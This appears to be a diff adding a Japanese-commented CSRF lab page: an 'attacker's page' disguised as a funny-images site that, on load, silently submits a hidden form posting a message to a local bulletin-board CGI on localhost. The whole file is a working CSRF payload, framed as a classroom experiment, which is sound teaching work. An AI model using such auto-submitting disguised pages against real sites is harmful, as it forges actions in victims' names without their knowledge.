@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<!-- CSRFの実験用の「攻撃者のページ」。python3 -m http.server 9000 --bind 127.0.0.1 で別のオリジンから出す -->
+<html lang="ja">
+<head><meta charset="UTF-8"><title>おもしろ画像まとめ</title></head>
+<body>
+<h1>おもしろ画像まとめ（読み込み中…）</h1>
+<!-- 見えないフォームを、ページを開いた瞬間に掲示板へ送信する -->
+<form id="f" method="post" action="http://localhost:8080/cgi-bin/bbs.cgi" style="display:none">
+  <input name="name" value="知らない人">
+  <input name="body" value="このページを開いただけで、勝手に投稿されました（CSRF）">
+</form>
+<script>document.getElementById('f').submit();</script>
+</body>
+</html>
